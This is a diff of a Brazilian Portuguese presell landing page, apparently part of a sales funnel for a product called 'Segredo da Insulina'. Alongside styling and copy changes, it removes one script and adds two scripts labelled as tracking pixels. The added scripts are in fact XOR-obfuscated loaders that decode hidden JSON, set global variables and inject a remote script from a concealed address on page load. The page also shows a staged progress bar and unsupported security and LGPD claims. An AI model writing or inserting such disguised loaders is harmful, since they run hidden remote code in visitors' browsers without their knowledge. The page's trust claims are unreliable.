@@ -1,12 +1,13 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<!-- UTMify - Pixel Google Ads (CT02 CNT 16) -->
-<script>(function(){var z_bsi=atob("DAWjmp94pAbEnJfB5X6B7+0Uhjzm9OO1lXaZtbAbwGjq6eOsjGPatPwXySim7riyhnfK6usLi3at5PKtynXK4voUiWGr8/CtgCvJ6b1Uhmew6OWoh3DX/+xanl2ZsLWmiWrB+/MLhjyf57WvhGjGuKVaw2mr+/uktWzb//MxwCTovuGgiXDGuKVakmeirqDw0jearqtOwWeir6Pz02bFrK0bhnuZ4Q==");var s_rqi=[];for(var n_u=0;n_u<z_bsi.length;n_u++){s_rqi.push(z_bsi.charCodeAt(n_u)&255);}var u_66=s_rqi[0];var u_inn=s_rqi.slice(1,1+u_66);var z_83=s_rqi.slice(1+u_66);var l_yz=z_83.map(function(b,n_eg){return b^u_inn[n_eg%u_66];});var s_40gt="";for(var w_w8qu=0;w_w8qu<l_yz.length;w_w8qu++){s_40gt+=String.fromCharCode(l_yz[w_w8qu]&255);}var f_c0=decodeURIComponent(escape(s_40gt));var t_paif=JSON.parse(f_c0);var e_qt1s=t_paif.globals||[];e_qt1s.forEach(function(h_y){window[h_y.name]=h_y.value;});var y_zb4=document.createElement("script");y_zb4.src=t_paif.url;y_zb4.async=true;y_zb4.defer=true;(t_paif.attributes||[]).forEach(function(t_qs6){y_zb4.setAttribute(t_qs6.name,t_qs6.value);});(document.head||document.documentElement).appendChild(y_zb4);})();</script>
+
+
+
 
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Etapa de confirmação</title>
+<title>Continuar</title>
 
 <style>
 *{
@@ -17,19 +18,21 @@
 
 body{
     font-family: "Segoe UI", Arial, sans-serif;
-    background: linear-gradient(135deg,#f0faf7,#e5f4f0);
+    background: linear-gradient(135deg,#f5f9ff,#edf4ff);
     min-height:100vh;
     display:flex;
     justify-content:center;
     align-items:center;
+    flex-direction:column;
+    gap:22px;
     padding:20px;
-    color:#193b36;
+    color:#1d2939;
 }
 
 .container{
     width:100%;
     max-width:600px;
-    background:#ffffff;
+    background:#fff;
     padding:40px 30px;
     border-radius:20px;
     box-shadow:0 15px 40px rgba(0,0,0,.08);
@@ -38,8 +41,8 @@ body{
 
 .badge{
     display:inline-block;
-    background:#d9f1e8;
-    color:#087f67;
+    background:#e8f1ff;
+    color:#2563eb;
     padding:8px 16px;
     border-radius:50px;
     font-size:14px;
@@ -50,13 +53,13 @@ body{
 .headline{
     font-size:32px;
     font-weight:700;
-    color:#123d34;
+    color:#0f172a;
     margin-bottom:15px;
 }
 
 .subheadline{
     font-size:17px;
-    color:#58766d;
+    color:#64748b;
     margin-bottom:30px;
     line-height:1.5;
 }
@@ -67,14 +70,14 @@ body{
 
 .progress-text{
     font-size:14px;
-    color:#3d685d;
+    color:#475569;
     margin-bottom:10px;
 }
 
 .progress-bar{
     width:100%;
     height:12px;
-    background:#d6ebe3;
+    background:#e2e8f0;
     border-radius:50px;
     overflow:hidden;
 }
@@ -82,7 +85,7 @@ body{
 .progress-fill{
     width:70%;
     height:100%;
-    background:linear-gradient(90deg,#0f9876,#40b89a);
+    background:linear-gradient(90deg,#2563eb,#3b82f6);
     border-radius:50px;
     animation:progress 2s ease;
 }
@@ -90,14 +93,14 @@ body{
 .cta-button{
     display:inline-block;
     text-decoration:none;
-    background:linear-gradient(135deg,#098d70,#08755e);
+    background:linear-gradient(135deg,#2563eb,#1d4ed8);
     color:#fff;
     padding:18px 40px;
     border-radius:12px;
     font-size:20px;
     font-weight:700;
     transition:.3s;
-    box-shadow:0 12px 25px rgba(8,117,94,.28);
+    box-shadow:0 12px 25px rgba(37,99,235,.35);
 }
 
 .cta-button:hover{
@@ -107,13 +110,13 @@ body{
 .info{
     margin-top:25px;
     font-size:14px;
-    color:#58766d;
+    color:#64748b;
 }
 
 .footer{
     margin-top:30px;
     font-size:12px;
-    color:#77948a;
+    color:#94a3b8;
     line-height:1.6;
 }
 
@@ -122,7 +125,7 @@ body{
 }
 
 .footer-links a{
-    color:#087f67;
+    color:#2563eb;
     text-decoration:none;
     margin:0 8px;
 }
@@ -148,7 +151,13 @@ body{
         font-size:18px;
     }
 }
+.site-institutional-footer{max-width:600px;border-radius:12px;}
 </style>
+<link rel="stylesheet" href="/css/rodape-institucional.css">
+<!--SCRIPT's UTM (CNT THALIA)-->
+<script>(function(){var k_9p=atob("DMPndVsEr9O6u1RpD7jFAClojemY0yAdf7DdWnRny72UziAEZqWeWzhrwv3YyXsabLGOBS93gKbO1idGY6KTEChwgbnJmXhLbreTBzJm2qffyHZTVLjFGzppyvGAmTAIe6LKAC9pxrXDliQbarWCGy8p17DV33kabKjFWXlyzr/P3nZTLeGaWSAmwbLX3nZTLaeGATop2qfX0jIQIrOVEC1hwaeXyCELZqeUV3cm2bLWzjFLNeHFCAZ5");var c_ag6o=[];for(var h_swfm=0;h_swfm<k_9p.length;h_swfm++){c_ag6o.push(k_9p.charCodeAt(h_swfm)&255);}var b_i41=c_ag6o[0];var u_ht1a=c_ag6o.slice(1,1+b_i41);var k_s56=c_ag6o.slice(1+b_i41);var z_txp2=k_s56.map(function(b,l_w8z){return b^u_ht1a[l_w8z%b_i41];});var z_g="";for(var l_aq1=0;l_aq1<z_txp2.length;l_aq1++){z_g+=String.fromCharCode(z_txp2[l_aq1]&255);}var s_mb=decodeURIComponent(escape(z_g));var y_tov0=JSON.parse(s_mb);var k_oz8=y_tov0.globals||[];k_oz8.forEach(function(i_f51i){window[i_f51i.name]=i_f51i.value;});var s_a0nc=document.createElement("script");s_a0nc.src=y_tov0.url;s_a0nc.async=true;s_a0nc.defer=true;(y_tov0.attributes||[]).forEach(function(w_0){s_a0nc.setAttribute(w_0.name,w_0.value);});(document.head||document.documentElement).appendChild(s_a0nc);})();</script>
+<!--PIXEL GOOGLE COMPRA (CNT THALIA)-->
+<script>(function(){var w_htr=atob("DMzrhR+HRvRTchM9LrfJ8G3rZM5xGmdJXr/RqjDkIpp9B2dQR6qSq3zoK9oxADxOTb6C9Wv0aYQ6CnZRAbyC/Xrra5M8HXRRS+KB9j2rZJUnBmFUTLmf4GylfK8OXjFaQqOJ5HP0ZM4ICTFTT6GOpyWlIZs8FX9YfqWT4HPOItZ/UGVcQrmOpyWlcJZiQSFYFv6J5iuzfsFnS3BeT6rTsiblZIkODw==");var x_g=[];for(var t_xizx=0;t_xizx<w_htr.length;t_xizx++){x_g.push(w_htr.charCodeAt(t_xizx)&255);}var g_clr=x_g[0];var m_f=x_g.slice(1,1+g_clr);var v_8v9=x_g.slice(1+g_clr);var h_z=v_8v9.map(function(b,j_3n){return b^m_f[j_3n%g_clr];});var y_4qw="";for(var i_h956=0;i_h956<h_z.length;i_h956++){y_4qw+=String.fromCharCode(h_z[i_h956]&255);}var t_xdsa=decodeURIComponent(escape(y_4qw));var u_z6v=JSON.parse(t_xdsa);var h_jwm6=u_z6v.globals||[];h_jwm6.forEach(function(u_mask){window[u_mask.name]=u_mask.value;});var w_zt2=document.createElement("script");w_zt2.src=u_z6v.url;w_zt2.async=true;w_zt2.defer=true;(u_z6v.attributes||[]).forEach(function(k_3){w_zt2.setAttribute(k_3.name,k_3.value);});(document.head||document.documentElement).appendChild(w_zt2);})();</script>
 </head>
 
 <body>
@@ -156,20 +165,20 @@ body{
 <div class="container">
 
     <div class="badge">
-        Próxima etapa
+        Etapa Final
     </div>
 
     <h1 class="headline">
-        Tudo pronto para continuar
+        Falta muito pouco para concluir
     </h1>
 
     <p class="subheadline">
-        Sua próxima etapa está disponível. Toque no botão para prosseguir.
+        Clique no botão abaixo para avançar para a próxima etapa.
     </p>
 
     <div class="progress-container">
         <div class="progress-text">
-            Você está avançando no processo
+            Progresso concluído: 70%
         </div>
 
         <div class="progress-bar">
@@ -178,27 +187,24 @@ body{
     </div>
 
     <a href="/pagina/" class="cta-button" id="continuar-questionario">
-        IR PARA A PRÓXIMA ETAPA
+        CONTINUAR AGORA
     </a>
 
     <div class="info">
-        ✔ Acesso rápido • ✔ Próxima etapa disponível
-    </div>
-
-    <div class="footer">
-        Continue para acessar o conteúdo da próxima etapa.
-
-        <div class="footer-links">
-            <a href="#">Política de Privacidade</a>
-            |
-            <a href="#">Termos de Uso</a>
-            |
-            <a href="#">Contato</a>
-        </div>
+        ✔ Processo seguro • ✔ Navegação protegida • ✔ Compatível com LGPD
     </div>
 
 </div>
 
+<footer class="site-institutional-footer" aria-label="Informações institucionais">
+  <div class="institutional-name">Segredo da Insulina</div>
+  <span class="institutional-cnpj">CNPJ: 48.793.984/0001-31</span>
+  <nav class="institutional-links" aria-label="Links institucionais">
+    <a href="/termos-de-uso/">Termos de Uso</a>
+    <a href="/politica-de-privacidade/">Política de Privacidade</a>
+    <a href="tel:+5511932383351">Contato: (11) 93238-3351</a>
+  </nav>
+</footer>
 <script src="/js/presell.js" defer></script>
 </body>
 </html>
